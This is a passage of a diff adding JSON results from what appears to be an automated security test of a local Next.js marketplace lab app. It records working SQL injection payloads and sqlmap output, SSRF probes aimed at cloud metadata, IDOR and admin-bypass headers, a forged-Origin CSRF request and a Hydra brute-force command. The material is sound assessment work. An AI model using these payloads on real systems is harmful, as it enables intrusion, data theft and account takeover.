\"window.__xss_marker_142857=1\"... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?search= Payload#12: ';window.__xss_marker_142857=1;//... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)",
+        "error": null,
+        "extra": {}
+      },
+      "T03": {
+        "id": "T03",
+        "name": "CSRF na Route Handler",
+        "category": "OWASP A01:2025 (Broken Access Control)",
+        "stride": [
+          "S",
+          "T"
+        ],
+        "variant": "baseline",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:11:53.880960",
+        "ended_at": "2026-05-27T23:11:53.953017",
+        "duration_seconds": 0.07206106185913086,
+        "exploited": true,
+        "severity": "high",
+        "evidence": {},
+        "steps_taken": [
+          "✓ Zalogowano jako user1",
+          "Wysłanie POST /api/contact z Origin: http://evil.attacker.example",
+          "HTTP 200",
+          "Body: {\"ok\":true}",
+          "🔴 PODATNY: wiadomość została przyjęta przez /api/contact"
+        ],
+        "manual_commands": [],
+        "raw_output": "✓ Zalogowano jako user1\nWysłanie POST /api/contact z Origin: http://evil.attacker.example\nHTTP 200\nBody: {\"ok\":true}\n🔴 PODATNY: wiadomość została przyjęta przez /api/contact",
+        "error": null,
+        "extra": {}
+      },
+      "T04": {
+        "id": "T04",
+        "name": "CSRF na Server Action",
+        "category": "OWASP A01:2025 (Broken Access Control)",
+        "stride": [
+          "S",
+          "T"
+        ],
+        "variant": "baseline",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:11:53.953775",
+        "ended_at": "2026-05-27T23:11:53.985061",
+        "duration_seconds": 0.03128695487976074,
+        "exploited": false,
+        "severity": "none",
+        "evidence": {},
+        "steps_taken": [
+          "✓ Zalogowano jako user1",
+          "Nie znaleziono Server Action ID — pomijam test"
+        ],
+        "manual_commands": [],
+        "raw_output": "✓ Zalogowano jako user1\nNie znaleziono Server Action ID — pomijam test",
+        "error": "Nie znaleziono Server Action ID",
+        "extra": {}
+      },
+      "T05": {
+        "id": "T05",
+        "name": "SQL injection",
+        "category": "OWASP A05:2025 (Injection)",
+        "stride": [
+          "T",
+          "I",
+          "E"
+        ],
+        "variant": "baseline",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:11:53.985330",
+        "ended_at": "2026-05-27T23:12:15.420619",
+        "duration_seconds": 21.4352924823761,
+        "exploited": true,
+        "severity": "high",
+        "evidence": {
+          "confirmed_payloads": [
+            {
+              "payload": "%' OR '1'='1",
+              "indicators": [
+                "boolean: 9 vs baseline 0"
+              ]
+            },
+            {
+              "payload": "%' OR '1'='2",
+              "indicators": [
+                "boolean: 9 vs baseline 0"
+              ]
+            },
+            {
+              "sqlmap": "confirmed vulnerable"
+            }
+          ],
+          "baseline_response_time": 0.0011661052703857422,
+          "sqlmap_available": true
+        },
+        "steps_taken": [
+          "=== Etap 1: szybkie sondy ===",
+          "Baseline: HTTP 200, time=0.00s",
+          "\nPayload: %'--...",
+          "  HTTP 200, time=0.00s",
+          "\nPayload: %'; SELECT 1--...",
+          "  HTTP 200, time=0.00s",
+          "\nPayload: %' AND 1=CAST((SELECT 1) AS int)--...",
+          "  HTTP 200, time=0.00s",
+          "\nPayload: %' OR '1'='1...",
+          "  HTTP 200, time=0.00s",
+          "  🔴 Wskaźniki: boolean: 9 vs baseline 0",
+          "\nPayload: %' OR '1'='2...",
+          "  HTTP 200, time=0.00s",
+          "  🔴 Wskaźniki: boolean: 9 vs baseline 0",
+          "\nPayload: %' OR pg_sleep(3) IS NULL--...",
+          "  HTTP 200, time=0.00s",
+          "\nPayload: %' UNION SELECT id,email,password_hash,password_hash,'active...",
+          "  HTTP 500, time=0.00s",
+          "\nPayload: %' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--...",
+          "  HTTP 500, time=0.00s",
+          "\nPayload: %' UNION SELECT 1,2,3,4,5,6,7,8--...",
+          "  HTTP 500, time=0.00s",
+          "\nsqlmap dostępny: True",
+          "\n=== Etap 2: sqlmap (głęboki skan) ===",
+          "r HAVING clause' injectable (with --string=\"RAM\")\n[23:11:55] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'\n[23:11:55] [INFO] testing 'PostgreSQL error-based - Parameter replace'\n[23:11:55] [INFO] testing 'PostgreSQL > 8.1 stacked queries (comment)'\n[23:11:55] [WARNING] time-based comparison requires larger statistical model, please wait..... (done)\n[23:12:05] [INFO] GET parameter 'q' appears to be 'PostgreSQL > 8.1 stacked queries (comment)' injectable \nfor the remaining tests, do you want to include all tests for 'PostgreSQL' extending provided level (2) and risk (1) values? [Y/n] Y\n[23:12:05] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'\n[23:12:15] [INFO] GET parameter 'q' appears to be 'PostgreSQL > 8.1 AND time-based blind' injectable \n[23:12:15] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'\n[23:12:15] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found\n[23:12:15] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test\n[23:12:15] [INFO] target URL appears to have 11 columns in query\n[23:12:15] [INFO] GET parameter 'q' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable\nGET parameter 'q' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N\nsqlmap identified the following injection point(s) with a total of 43 HTTP(s) requests:\n---\nParameter: q (GET)\n    Type: boolean-based blind\n    Title: AND boolean-based blind - WHERE or HAVING clause\n    Payload: q=1%' AND 3312=3312 AND 'EmmZ%'='EmmZ\n\n    Type: stacked queries\n    Title: PostgreSQL > 8.1 stacked queries (comment)\n    Payload: q=1%';SELECT PG_SLEEP(5)--\n\n    Type: time-based blind\n    Title: PostgreSQL > 8.1 AND time-based blind\n    Payload: q=1%' AND 4987=(SELECT 4987 FROM PG_SLEEP(5)) AND 'HPbF%'='HPbF\n\n    Type: UNION query\n    Title: Generic UNION query (NULL) - 11 columns\n    Payload: q=1%' UNION ALL SELECT NULL,NULL,NULL,NULL,(CHR(113)||CHR(113)||CHR(112)||CHR(98)||CHR(113))||(CHR(65)||CHR(98)||CHR(79)||CHR(73)||CHR(98)||CHR(122)||CHR(114)||CHR(100)||CHR(114)||CHR(87)||CHR(117)||CHR(73)||CHR(71)||CHR(89)||CHR(76)||CHR(67)||CHR(98)||CHR(98)||CHR(117)||CHR(74)||CHR(90)||CHR(100)||CHR(102)||CHR(74)||CHR(76)||CHR(82)||CHR(65)||CHR(99)||CHR(118)||CHR(119)||CHR(65)||CHR(86)||CHR(100)||CHR(84)||CHR(99)||CHR(103)||CHR(105)||CHR(122)||CHR(73)||CHR(120))||(CHR(113)||CHR(106)||CHR(122)||CHR(122)||CHR(113)),NULL,NULL,NULL,NULL,NULL,NULL-- rFgT\n---\n[23:12:15] [INFO] the back-end DBMS is PostgreSQL\nback-end DBMS: PostgreSQL\n[23:12:15] [WARNING] HTTP error codes detected during run:\n500 (Internal Server Error) - 15 times\n[23:12:15] [INFO] fetched data logged to text files under '/tmp/sqlmap-out/app'\n[23:12:15] [WARNING] your sqlmap version is outdated\n\n[*] ending @ 23:12:15 /2026-05-27/\n\n",
+          "🔴 sqlmap potwierdził podatność"
+        ],
+        "manual_commands": [],
+        "raw_output": "=== Etap 1: szybkie sondy ===\nBaseline: HTTP 200, time=0.00s\n\nPayload: %'--...\n  HTTP 200, time=0.00s\n\nPayload: %'; SELECT 1--...\n  HTTP 200, time=0.00s\n\nPayload: %' AND 1=CAST((SELECT 1) AS int)--...\n  HTTP 200, time=0.00s\n\nPayload: %' OR '1'='1...\n  HTTP 200, time=0.00s\n  🔴 Wskaźniki: boolean: 9 vs baseline 0\n\nPayload: %' OR '1'='2...\n  HTTP 200, time=0.00s\n  🔴 Wskaźniki: boolean: 9 vs baseline 0\n\nPayload: %' OR pg_sleep(3) IS NULL--...\n  HTTP 200, time=0.00s\n\nPayload: %' UNION SELECT id,email,password_hash,password_hash,'active...\n  HTTP 500, time=0.00s\n\nPayload: %' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--...\n  HTTP 500, time=0.00s\n\nPayload: %' UNION SELECT 1,2,3,4,5,6,7,8--...\n  HTTP 500, time=0.00s\n\nsqlmap dostępny: True\n\n=== Etap 2: sqlmap (głęboki skan) ===\nr HAVING clause' injectable (with --string=\"RAM\")\n[23:11:55] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'\n[23:11:55] [INFO] testing 'PostgreSQL error-based - Parameter replace'\n[23:11:55] [INFO] testing 'PostgreSQL > 8.1 stacked queries (comment)'\n[23:11:55] [WARNING] time-based comparison requires larger statistical model, please wait..... (done)\n[23:12:05] [INFO] GET parameter 'q' appears to be 'PostgreSQL > 8.1 stacked queries (comment)' injectable \nfor the remaining tests, do you want to include all tests for 'PostgreSQL' extending provided level (2) and risk (1) values? [Y/n] Y\n[23:12:05] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'\n[23:12:15] [INFO] GET parameter 'q' appears to be 'PostgreSQL > 8.1 AND time-based blind' injectable \n[23:12:15] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'\n[23:12:15] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found\n[23:12:15] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test\n[23:12:15] [INFO] target URL appears to have 11 columns in query\n[23:12:15] [INFO] GET parameter 'q' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable\nGET parameter 'q' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N\nsqlmap identified the following injection point(s) with a total of 43 HTTP(s) requests:\n---\nParameter: q (GET)\n    Type: boolean-based blind\n    Title: AND boolean-based blind - WHERE or HAVING clause\n    Payload: q=1%' AND 3312=3312 AND 'EmmZ%'='EmmZ\n\n    Type: stacked queries\n    Title: PostgreSQL > 8.1 stacked queries (comment)\n    Payload: q=1%';SELECT PG_SLEEP(5)--\n\n    Type: time-based blind\n    Title: PostgreSQL > 8.1 AND time-based blind\n    Payload: q=1%' AND 4987=(SELECT 4987 FROM PG_SLEEP(5)) AND 'HPbF%'='HPbF\n\n    Type: UNION query\n    Title: Generic UNION query (NULL) - 11 columns\n    Payload: q=1%' UNION ALL SELECT NULL,NULL,NULL,NULL,(CHR(113)||CHR(113)||CHR(112)||CHR(98)||CHR(113))||(CHR(65)||CHR(98)||CHR(79)||CHR(73)||CHR(98)||CHR(122)||CHR(114)||CHR(100)||CHR(114)||CHR(87)||CHR(117)||CHR(73)||CHR(71)||CHR(89)||CHR(76)||CHR(67)||CHR(98)||CHR(98)||CHR(117)||CHR(74)||CHR(90)||CHR(100)||CHR(102)||CHR(74)||CHR(76)||CHR(82)||CHR(65)||CHR(99)||CHR(118)||CHR(119)||CHR(65)||CHR(86)||CHR(100)||CHR(84)||CHR(99)||CHR(103)||CHR(105)||CHR(122)||CHR(73)||CHR(120))||(CHR(113)||CHR(106)||CHR(122)||CHR(122)||CHR(113)),NULL,NULL,NULL,NULL,NULL,NULL-- rFgT\n---\n[23:12:15] [INFO] the back-end DBMS is PostgreSQL\nback-end DBMS: PostgreSQL\n[23:12:15] [WARNING] HTTP error codes detected during run:\n500 (Internal Server Error) - 15 times\n[23:12:15] [INFO] fetched data logged to text files under '/tmp/sqlmap-out/app'\n[23:12:15] [WARNING] your sqlmap version is outdated\n\n[*] ending @ 23:12:15 /2026-05-27/\n\n\n🔴 sqlmap potwierdził podatność",
+        "error": null,
+        "extra": {}
+      },
+      "T06": {
+        "id": "T06",
+        "name": "SSRF",
+        "category": "OWASP A01:2025 (Broken Access Control — SSRF)",
+        "stride": [
+          "I",
+          "T"
+        ],
+        "variant": "baseline",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:12:15.421139",
+        "ended_at": "2026-05-27T23:12:17.516424",
+        "duration_seconds": 2.095285654067993,
+        "exploited": true,
+        "severity": "high",
+        "evidence": {
+          "successful_targets": [
+            {
+              "param": "api_url",
+              "value": "http://localhost:3000/api/admin/users",
+              "signals": [
+                "title",
+                "description",
+                "ogłoszeń"
+              ]
+            },
+            {
+              "param": "api_url",
+              "value": "http://localhost:3000/",
+              "signals": [
+                "listings",
+                "title",
+                "description",
+                "ogłoszeń"
+              ]
+            }
+          ],
+          "variant_tests": "baseline",
+          "control_status": 500
+        },
+        "steps_taken": [
+          "Kontrola: HTTP 500",
+          "\n--- Test: api_url=http://169.254.169.254/latest/meta-data/ (AWS metadata) ---",
+          "HTTP 500, time=2.1s",
+          "  Body (0B): ",
+          "🟢 Brak sygnałów SSRF",
+          "\n--- Test: api_url=http://postgres:5432/ (PostgreSQL) ---",
+          "HTTP 500, time=0.0s",
+          "  Body (0B): ",
+          "🟢 Brak sygnałów SSRF",
+          "\n--- Test: api_url=http://localhost:3000/api/admin/users (admin API) ---",
+          "HTTP 404, time=0.0s",
+          "  Body (1500B): <!DOCTYPE html><html lang=\"pl\" class=\"__variable_246ccd __variable_4c40f6\"><head><meta charSet=\"utf-8\"/><meta name=\"viewport\" content=\"width=device-width, initial-scale=1\"/><link rel=\"stylesheet\" href → sygnały: ['title', 'description', 'ogłoszeń']",
+          "🔴 PODATNY: wyciek danych SSRF: ['title', 'description', 'ogłoszeń']",
+          "\n--- Test: api_url=http://localhost:3000/ (app root (self-SSRF)) ---",
+          "HTTP 200, time=0.0s",
+          "  Body (1500B): <!DOCTYPE html><html lang=\"pl\" class=\"__variable_246ccd __variable_4c40f6\"><head><meta charSet=\"utf-8\"/><meta name=\"viewport\" content=\"width=device-width, initial-scale=1\"/><link rel=\"stylesheet\" href → sygnały: ['listings', 'title', 'description', 'ogłoszeń']",
+          "🔴 PODATNY: wyciek danych SSRF: ['listings', 'title', 'description', 'ogłoszeń']"
+        ],
+        "manual_commands": [],
+        "raw_output": "Kontrola: HTTP 500\n\n--- Test: api_url=http://169.254.169.254/latest/meta-data/ (AWS metadata) ---\nHTTP 500, time=2.1s\n  Body (0B): \n🟢 Brak sygnałów SSRF\n\n--- Test: api_url=http://postgres:5432/ (PostgreSQL) ---\nHTTP 500, time=0.0s\n  Body (0B): \n🟢 Brak sygnałów SSRF\n\n--- Test: api_url=http://localhost:3000/api/admin/users (admin API) ---\nHTTP 404, time=0.0s\n  Body (1500B): <!DOCTYPE html><html lang=\"pl\" class=\"__variable_246ccd __variable_4c40f6\"><head><meta charSet=\"utf-8\"/><meta name=\"viewport\" content=\"width=device-width, initial-scale=1\"/><link rel=\"stylesheet\" href → sygnały: ['title', 'description', 'ogłoszeń']\n🔴 PODATNY: wyciek danych SSRF: ['title', 'description', 'ogłoszeń']\n\n--- Test: api_url=http://localhost:3000/ (app root (self-SSRF)) ---\nHTTP 200, time=0.0s\n  Body (1500B): <!DOCTYPE html><html lang=\"pl\" class=\"__variable_246ccd __variable_4c40f6\"><head><meta charSet=\"utf-8\"/><meta name=\"viewport\" content=\"width=device-width, initial-scale=1\"/><link rel=\"stylesheet\" href → sygnały: ['listings', 'title', 'description', 'ogłoszeń']\n🔴 PODATNY: wyciek danych SSRF: ['listings', 'title', 'description', 'ogłoszeń']",
+        "error": null,
+        "extra": {}
+      },
+      "T07": {
+        "id": "T07",
+        "name": "IDOR",
+        "category": "OWASP A01:2025 (Broken Access Control)",
+        "stride": [
+          "I",
+          "E"
+        ],
+        "variant": "baseline",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:12:17.516706",
+        "ended_at": "2026-05-27T23:12:17.584387",
+        "duration_seconds": 0.06768655776977539,
+        "exploited": true,
+        "severity": "critical",
+        "evidence": {
+          "successful_operations": [
+            "EDIT",
+            "DELETE"
+          ],
+          "victim_listing_id": "7c8145e5-5eab-404f-b78b-a1d837ba1351"
+        },
+        "steps_taken": [
+          "✓ Zalogowano user1",
+          "POST /api/listings → HTTP 201",
+          "User1 utworzył ogłoszenie: 7c8145e5-5eab-404f-b78b-a1d837ba1351",
+          "✓ Zalogowano user2",
+          "\n[READ] HTTP 200",
+          "[EDIT] HTTP 200: [{\"id\":\"7c8145e5-5eab-404f-b78b-a1d837ba1351\",\"title\":\"PRZEJĘTE\",\"description\":\"undefined\",\"price\":\"0.01\",\"currency\":\"PLN\",\"image_url\":null,\"status\":\"active\",\"author_id\":\"49def29e-b3fc-4ce3-a784-6cede",
+          "🔴 PODATNY: user2 edytuje ogłoszenie user1",
+          "[DELETE] HTTP 204",
+          "🔴 PODATNY: user2 usuwa ogłoszenie user1"
+        ],
+        "manual_commands": [],
+        "raw_output": "✓ Zalogowano user1\nPOST /api/listings → HTTP 201\nUser1 utworzył ogłoszenie: 7c8145e5-5eab-404f-b78b-a1d837ba1351\n✓ Zalogowano user2\n\n[READ] HTTP 200\n[EDIT] HTTP 200: [{\"id\":\"7c8145e5-5eab-404f-b78b-a1d837ba1351\",\"title\":\"PRZEJĘTE\",\"description\":\"undefined\",\"price\":\"0.01\",\"currency\":\"PLN\",\"image_url\":null,\"status\":\"active\",\"author_id\":\"49def29e-b3fc-4ce3-a784-6cede\n🔴 PODATNY: user2 edytuje ogłoszenie user1\n[DELETE] HTTP 204\n🔴 PODATNY: user2 usuwa ogłoszenie user1",
+        "error": null,
+        "extra": {}
+      },
+      "T08": {
+        "id": "T08",
+        "name": "Admin bypass",
+        "category": "OWASP A01:2025 (Broken Access Control)",
+        "stride": [
+          "E"
+        ],
+        "variant": "baseline",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:12:17.585162",
+        "ended_at": "2026-05-27T23:12:17.782286",
+        "duration_seconds": 0.19712519645690918,
+        "exploited": true,
+        "severity": "critical",
+        "evidence": {
+          "accessible_paths": [
+            {
+              "path": "/admin",
+              "bypass": "no-session"
+            },
+            {
+              "path": "/admin",
+              "bypass": "x-middleware-subrequest"
+            },
+            {
+              "path": "/admin",
+              "bypass": "Next-Router-Prefetch,RSC"
+            },
+            {
+              "path": "/admin",
+              "bypass": "X-Forwarded-Host"
+            },
+            {
+              "path": "/admin/users",
+              "bypass": "no-session"
+            },
+            {
+              "path": "/admin/users",
+              "bypass": "x-middleware-subrequest"
+            },
+            {
+              "path": "/admin/users",
+              "bypass": "Next-Router-Prefetch,RSC"
+            },
+            {
+              "path": "/admin/users",
+              "bypass": "X-Forwarded-Host"
+            },
+            {
+              "path": "/admin/listings",
+              "bypass": "no-session"
+            },
+            {
+              "path": "/admin/listings",
+              "bypass": "x-middleware-subrequest"
+            },
+            {
+              "path": "/admin/listings",
+              "bypass": "Next-Router-Prefetch,RSC"
+            },
+            {
+              "path": "/admin/listings",
+              "bypass": "X-Forwarded-Host"
+            },
+            {
+              "path": "/admin",
+              "bypass": "normal-user"
+            },
+            {
+              "path": "/admin/users",
+              "bypass": "normal-user"
+            },
+            {
+              "path": "/admin/listings",
+              "bypass": "normal-user"
+            }
+          ]
+        },
+        "steps_taken": [
+          "GET /admin [no-session] -> 200",
+          "  🔴 PODATNY: dostęp do panelu admina!",
+          "GET /admin [x-middleware-subrequest] -> 200",
+          "  🔴 PODATNY: dostęp do panelu admina!",
+          "GET /admin [Next-Router-Prefetch,RSC] -> 200",
+          "  🔴 PODATNY: dostęp do panelu admina!",
+          "GET /admin [X-Forwarded-Host] -> 200",
+          "  🔴 PODATNY: dostęp do panelu admina!",
+          "GET /admin/users [no-session] -> 200",
+          "  🔴 PODATNY: dostęp do panelu admina!",
+          "GET /admin/users [x-middleware-subrequest] -> 200",
+          "  🔴 PODATNY: dostęp do panelu admina!",
+          "GET /admin/users [Next-Router-Prefetch,RSC] -> 200",
+          "  🔴 PODATNY: dostęp do panelu admina!",
+          "GET /admin/users [X-Forwarded-Host] -> 200",
+          "  🔴 PODATNY: dostęp do panelu admina!",
+          "GET /admin/listings [no-session] -> 200",
+          "  🔴 PODATNY: dostęp do panelu admina!",
+          "GET /admin/listings [x-middleware-subrequest] -> 200",
+          "  🔴 PODATNY: dostęp do panelu admina!",
+          "GET /admin/listings [Next-Router-Prefetch,RSC] -> 200",
+          "  🔴 PODATNY: dostęp do panelu admina!",
+          "GET /admin/listings [X-Forwarded-Host] -> 200",
+          "  🔴 PODATNY: dostęp do panelu admina!",
+          "GET /api/admin/users [no-session] -> 404",
+          "GET /api/admin/users [x-middleware-subrequest] -> 404",
+          "GET /api/admin/users [Next-Router-Prefetch,RSC] -> 404",
+          "GET /api/admin/users [X-Forwarded-Host] -> 404",
+          "GET /api/admin/listings [no-session] -> 404",
+          "GET /api/admin/listings [x-middleware-subrequest] -> 404",
+          "GET /api/admin/listings [Next-Router-Prefetch,RSC] -> 404",
+          "GET /api/admin/listings [X-Forwarded-Host] -> 404",
+          "✓ Zalogowano jako user1 do testu admin bypass",
+          "GET /admin [normal-user] -> 200",
+          "  🔴 PODATNY: zwykły user widzi panel admina!",
+          "GET /admin/users [normal-user] -> 200",
+          "  🔴 PODATNY: zwykły user widzi panel admina!",
+          "GET /admin/listings [normal-user] -> 200",
+          "  🔴 PODATNY: zwykły user widzi panel admina!"
+        ],
+        "manual_commands": [],
+        "raw_output": "GET /admin [no-session] -> 200\n  🔴 PODATNY: dostęp do panelu admina!\nGET /admin [x-middleware-subrequest] -> 200\n  🔴 PODATNY: dostęp do panelu admina!\nGET /admin [Next-Router-Prefetch,RSC] -> 200\n  🔴 PODATNY: dostęp do panelu admina!\nGET /admin [X-Forwarded-Host] -> 200\n  🔴 PODATNY: dostęp do panelu admina!\nGET /admin/users [no-session] -> 200\n  🔴 PODATNY: dostęp do panelu admina!\nGET /admin/users [x-middleware-subrequest] -> 200\n  🔴 PODATNY: dostęp do panelu admina!\nGET /admin/users [Next-Router-Prefetch,RSC] -> 200\n  🔴 PODATNY: dostęp do panelu admina!\nGET /admin/users [X-Forwarded-Host] -> 200\n  🔴 PODATNY: dostęp do panelu admina!\nGET /admin/listings [no-session] -> 200\n  🔴 PODATNY: dostęp do panelu admina!\nGET /admin/listings [x-middleware-subrequest] -> 200\n  🔴 PODATNY: dostęp do panelu admina!\nGET /admin/listings [Next-Router-Prefetch,RSC] -> 200\n  🔴 PODATNY: dostęp do panelu admina!\nGET /admin/listings [X-Forwarded-Host] -> 200\n  🔴 PODATNY: dostęp do panelu admina!\nGET /api/admin/users [no-session] -> 404\nGET /api/admin/users [x-middleware-subrequest] -> 404\nGET /api/admin/users [Next-Router-Prefetch,RSC] -> 404\nGET /api/admin/users [X-Forwarded-Host] -> 404\nGET /api/admin/listings [no-session] -> 404\nGET /api/admin/listings [x-middleware-subrequest] -> 404\nGET /api/admin/listings [Next-Router-Prefetch,RSC] -> 404\nGET /api/admin/listings [X-Forwarded-Host] -> 404\n✓ Zalogowano jako user1 do testu admin bypass\nGET /admin [normal-user] -> 200\n  🔴 PODATNY: zwykły user widzi panel admina!\nGET /admin/users [normal-user] -> 200\n  🔴 PODATNY: zwykły user widzi panel admina!\nGET /admin/listings [normal-user] -> 200\n  🔴 PODATNY: zwykły user widzi panel admina!",
+        "error": null,
+        "extra": {}
+      },
+      "T09": {
+        "id": "T09",
+        "name": "Cache poisoning ISR",
+        "category": "OWASP A08:2025 (Software & Data Integrity Failures)",
+        "stride": [
+          "T"
+        ],
+        "variant": "baseline",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:12:17.782782",
+        "ended_at": "2026-05-27T23:12:17.814051",
+        "duration_seconds": 0.03127002716064453,
+        "exploited": false,
+        "severity": "none",
+        "evidence": {
+          "found_endpoint": false,
+          "unauthenticated_access": false,
+          "correct_token_status": null,
+          "paths_tested": [
+            "/api/revalidate",
+            "/api/revalidate/",
+            "/api/revalidate?secret="
+          ]
+        },
+        "steps_taken": [
+          "\n--- Test: POST http://app:3000/api/revalidate ---",
+          "  [no token] -> HTTP 404",
+          "  [wrong token] -> HTTP 404",
+          "  [GET] -> HTTP 404",
+          "\n--- Test: POST http://app:3000/api/revalidate/ ---",
+          "  [no token] -> HTTP 404",
+          "  [wrong token] -> HTTP 404",
+          "  [GET] -> HTTP 404",
+          "\n--- Test: POST http://app:3000/api/revalidate?secret= ---",
+          "  [no token] -> HTTP 404",
+          "  [wrong token] -> HTTP 404",
+          "  [GET] -> HTTP 404"
+        ],
+        "manual_commands": [],
+        "raw_output": "\n--- Test: POST http://app:3000/api/revalidate ---\n  [no token] -> HTTP 404\n  [wrong token] -> HTTP 404\n  [GET] -> HTTP 404\n\n--- Test: POST http://app:3000/api/revalidate/ ---\n  [no token] -> HTTP 404\n  [wrong token] -> HTTP 404\n  [GET] -> HTTP 404\n\n--- Test: POST http://app:3000/api/revalidate?secret= ---\n  [no token] -> HTTP 404\n  [wrong token] -> HTTP 404\n  [GET] -> HTTP 404",
+        "error": null,
+        "extra": {}
+      },
+      "T10": {
+        "id": "T10",
+        "name": "Brak security headers",
+        "category": "OWASP A02:2025 (Security Misconfiguration)",
+        "stride": [
+          "T",
+          "I"
+        ],
+        "variant": "baseline",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:12:17.814268",
+        "ended_at": "2026-05-27T23:12:17.818133",
+        "duration_seconds": 0.003866434097290039,
+        "exploited": true,
+        "severity": "high",
+        "evidence": {
+          "score": 0,
+          "grade": "F",
+          "headers": {
+            "Content-Security-Policy": {
+              "present": false,
+              "value": null
+            },
+            "Strict-Transport-Security": {
+              "present": false,
+              "value": null
+            },
+            "X-Frame-Options": {
+              "present": false,
+              "value": null
+            },
+            "X-Content-Type-Options": {
+              "present": false,
+              "value": null
+            },
+            "Referrer-Policy": {
+              "present": false,
+              "value": null
+            },
+            "Permissions-Policy": {
+              "present": false,
+              "value": null
+            },
+            "Cross-Origin-Opener-Policy": {
+              "present": false,
+              "value": null
+            },
+            "Cross-Origin-Embedder-Policy": {
+              "present": false,
+              "value": null
+            },
+            "Cross-Origin-Resource-Policy": {
+              "present": false,
+              "value": null
+            }
+          }
+        },
+        "steps_taken": [
+          "Score: 0/100, Grade: F",
+          "Present: 0/9",
+          "Missing: Content-Security-Policy, Strict-Transport-Security, X-Frame-Options, X-Content-Type-Options, Referrer-Policy, Permissions-Policy, Cross-Origin-Opener-Policy, Cross-Origin-Embedder-Policy, Cross-Origin-Resource-Policy",
+          "  ⚠ Brakujące: Content-Security-Policy, Strict-Transport-Security, X-Frame-Options, X-Content-Type-Options, Referrer-Policy, Permissions-Policy, Cross-Origin-Opener-Policy, Cross-Origin-Embedder-Policy, Cross-Origin-Resource-Policy"
+        ],
+        "manual_commands": [],
+        "raw_output": "Score: 0/100, Grade: F\n\n{\n  \"Content-Security-Policy\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"Strict-Transport-Security\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"X-Frame-Options\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"X-Content-Type-Options\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"Referrer-Policy\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"Permissions-Policy\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"Cross-Origin-Opener-Policy\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"Cross-Origin-Embedder-Policy\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"Cross-Origin-Resource-Policy\": {\n    \"present\": false,\n    \"value\": null\n  }\n}",
+        "error": null,
+        "extra": {}
+      },
+      "T11": {
+        "id": "T11",
+        "name": "Brute force login",
+        "category": "OWASP A07:2025 (Authentication Failures)",
+        "stride": [
+          "S"
+        ],
+        "variant": "baseline",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:12:17.818379",
+        "ended_at": "2026-05-27T23:12:18.525510",
+        "duration_seconds": 0.7071342468261719,
+        "exploited": true,
+        "severity": "high",
+        "evidence": {
+          "hydra": {
+            "tool": "hydra",
+            "password_found": false,
+            "hydra_output": " *** ignore laws and ethics anyway).\n\nHydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-05-27 23:12:18\n[DATA] max 4 tasks per 1 server, overall 4 tasks, 200 login tries (l:1/p:200), ~50 tries per task\n[DATA] attacking http-post-form://[app:3000]:80/api/login:email=jan@nextmarket.test&password=^PASS^:F=401\n0 of 1 target completed, 0 valid password found\nHydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-05-27 23:12:18\n[ERROR] could not resolve address: app:3000\n"
+          },
+          "rate_limit": {
+            "attempts": 200,
+            "duration_seconds": 0.17,
+            "throughput_per_second": 1161.72,
+            "status_distribution": {
+              "200": 0,
+              "302": 0,
+              "401": 200,
+              "429": 0,
+              "other": 0
+            },
+            "blocked_429": 0,
+            "block_rate_percent": 0.0,
+            "average_response_ms": 7.6,
+            "no_rate_limit": true
+          }
+        },
+        "steps_taken": [
+          "=== Hydra brute-force ===",
+          "Running: hydra -l jan@nextmarket.test -P /tmp/hydra-wordlist.txt app:3000 http-post-form /api/login:email=jan@nextmarket.test&password=^PASS^:F=401 -t 4 -f -I -o /tmp/hydra-out.txt",
+          "Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).\n\nHydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-05-27 23:12:18\n[DATA] max 4 tasks per 1 server, overall 4 tasks, 200 login tries (l:1/p:200), ~50 tries per task\n[DATA] attacking http-post-form://[app:3000]:80/api/login:email=jan@nextmarket.test&password=^PASS^:F=401\n0 of 1 target completed, 0 valid password found\nHydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-05-27 23:12:18\n[ERROR] could not resolve address: app:3000\n",
+          "🟢 Hydra: wszystkie próby odrzucone",
+          "\n=== Rate limiting check (Python) ===",
+          "\nWykonano 200 prób w 0.2s",
